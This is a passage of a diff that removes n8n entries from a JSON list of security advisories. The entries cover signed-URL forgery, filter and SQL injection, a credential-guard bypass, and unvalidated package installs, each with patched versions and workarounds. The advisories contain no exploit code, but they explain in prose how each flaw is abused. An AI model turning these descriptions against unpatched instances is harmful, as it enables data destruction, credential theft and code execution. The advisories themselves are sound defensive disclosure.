-      "details": "## Impact\n\nThe signed resume URL for a Send-and-Wait approval interpolated a caller-controlled node ID, and traversal sequences in it were resolved before signing. The signature covered only the path and query, with nothing binding it to the originating workflow, project or owner — so anyone able to save a workflow could mint a valid approval URL for a gate in a project they cannot read, in either direction, and it stayed valid for every future execution.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6, and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit active Send-and-Wait workflows and monitor their execution history for unexpected approval or decline events.\n- Limit workflow-creation permissions to users who require them.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:L/UI:N/VC:N/VI:H/VA:N/SC:N/SI:H/SA:N",
-      "publishedAt": "2026-09-16T08:23:19Z",
-      "updatedAt": "2026-09-16T08:23:19Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-597w-c3jh-g8fg"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-xrqg-3xcp-h45x",
-      "ghsaId": "GHSA-xrqg-3xcp-h45x",
-      "cveId": null,
-      "aliases": [],
-      "title": "Supabase Node Filters (String) Mode Allows PostgREST Filter Injection",
-      "summary": "Supabase Node Filters (String) Mode Allows PostgREST Filter Injection",
-      "details": "## Impact\n\nThe Supabase node's \"Filters (String)\" mode inserted its field into the query sent to the database with no escaping, and the field accepts expressions. Where a workflow builds it from untrusted input, whoever controls that input could widen the filter beyond the intended row: reading every row in the table, updating them all, or deleting them all. Confirmed for read and for delete, where a single request emptied the table.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6, and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Audit all workflows using the Supabase node's `Filters (String)` mode and identify any where the filter value is built from an expression referencing external or untrusted data.\n- Replace `Filters (String)` with the `Build Manually` filter mode, which uses parameterized filter construction and is not affected by this issue.\n- Restrict access to any workflow triggers (e.g. webhooks) that feed untrusted data into a Supabase `Filters (String)` field.\n- Restrict n8n instance access to fully trusted users only.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7.1,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:N/VI:N/VA:N/SC:H/SI:H/SA:H",
-      "publishedAt": "2026-09-16T08:23:16Z",
-      "updatedAt": "2026-09-16T08:23:16Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-xrqg-3xcp-h45x"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-7gjv-rcf8-x5qc",
-      "ghsaId": "GHSA-7gjv-rcf8-x5qc",
-      "cveId": null,
-      "aliases": [],
-      "title": "Duplicate Node IDs Bypass Workflow Credential Tamper Guard, Exposing Credentials to a Shared Workflow Editor",
-      "summary": "Duplicate Node IDs Bypass Workflow Credential Tamper Guard, Exposing Credentials to a Shared Workflow Editor",
-      "details": "## Impact\n\nWorkflows shared with an editor keep credential-bearing nodes read-only, reverting on save any node that references a credential the editor cannot access. The revert matched nodes by id while the runtime matches them by name, so of two nodes sharing an id only one was reverted — the other kept the editor's parameters and the victim's credential reference, letting them send the secret to a host they control.\n\n## Patches\n\nThe issue has been fixed in n8n version 1.123.80. Users should upgrade to this version or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit shared workflows and remove the Editor role from any users who do not require it.\n- Review workflow nodes for unexpected credential references or external URLs and rotate any credentials that may have been exposed.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7.1,
-      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:N/VA:N/SC:H/SI:H/SA:H",
-      "publishedAt": "2026-09-16T08:23:12Z",
-      "updatedAt": "2026-09-16T08:23:12Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-7gjv-rcf8-x5qc"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-4wf3-rgqr-xcp3",
-      "ghsaId": "GHSA-4wf3-rgqr-xcp3",
-      "cveId": null,
-      "aliases": [],
-      "title": "SQL Injection in Oracle Database Node Delete Table Drop Operation",
-      "summary": "SQL Injection in Oracle Database Node Delete Table Drop Operation",
-      "details": "## Impact\n\nThe Oracle Database node's Delete Table → Drop operation inserts the table and schema values into a dynamically built PL/SQL statement without neutralising single quotes, so a quote in either field appends attacker-chosen SQL to what runs. Both fields can be bound to upstream data by expression. Where one is bound to an untrusted source, whoever controls that data can run DDL or DML against the connected database, bounded by the credential's privileges — demonstrated as the unrecoverable drop of an arbitrary table. No confidentiality impact was shown.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6, and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Audit Oracle Database node workflows and ensure the `table` and `schema` fields are not bound to untrusted external data sources.\n- Disable the Oracle Database node by adding `n8n-nodes-base.oracleDatabase` to the `NODES_EXCLUDE` environment variable if it is not required.\n- Restrict the Oracle credential used by affected workflows to the minimum necessary privileges.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7,
-      "cvssVector": "CVSS:4.0/AV:N/AC:H/AT:P/PR:N/UI:N/VC:N/VI:N/VA:N/SC:N/SI:H/SA:H",
-      "publishedAt": "2026-09-16T08:23:07Z",
-      "updatedAt": "2026-09-16T08:23:07Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-4wf3-rgqr-xcp3"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
-      ]
-    },
-    {
-      "id": "GHSA-fmmv-p585-7c8x",
-      "ghsaId": "GHSA-fmmv-p585-7c8x",
-      "cveId": null,
-      "aliases": [],
-      "title": "Community Package Install Validation Bypass via PubSub in Queue Mode Deployments",
-      "summary": "Community Package Install Validation Bypass via PubSub in Queue Mode Deployments",
-      "details": "## Impact\n\nIn deployments using Redis for scaling (queue mode), the internal handler that installs a community package applied none of the checks the normal install path performs — name and prefix validation, the install-permission check, checksum verification, and the npm safety check. Anyone able to write to that Redis instance could have n8n download, install and load any npm package on every instance in the cluster, with no n8n account, while that action is otherwise restricted to the instance owner.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.80, 2.39.6, and 2.40.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict access to the Redis instance to only trusted n8n components, using authentication and network-level controls (firewall rules, private networking).\n- Disable community package installation by setting `N8N_COMMUNITY_PACKAGES_ENABLED=false` if community nodes are not required.\n- Audit installed community packages for any unexpected entries and remove them.\n- Restrict n8n instance access to fully trusted users only.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
-      "severity": "high",
-      "cvssScore": 7.5,
-      "cvssVector": "CVSS:4.0/AV:A/AC:L/AT:P/PR:L/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N",
-      "publishedAt": "2026-09-16T08:22:44Z",
-      "updatedAt": "2026-09-16T08:22:44Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.80 or later. Affected versions: < 1.123.80.\n- n8n (npm) to 2.39.6 or later. Affected versions: < 2.39.6.\n- n8n (npm) to 2.40.1 or later. Affected versions: < 2.40.1.",
-      "affected": [
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 1.123.80",
-          "fixedVersion": "1.123.80"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.39.6",
-          "fixedVersion": "2.39.6"
-        },
-        {
-          "projectId": "n8n",
-          "ecosystem": "npm",
-          "packageName": "n8n",
-          "vulnerableRange": "< 2.40.1",
-          "fixedVersion": "2.40.1"
-        }
-      ],
-      "references": [
-        "https://github.com/n8n-io/n8n/security/advisories/GHSA-fmmv-p585-7c8x"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "n8n"
       ]
     }
   ]
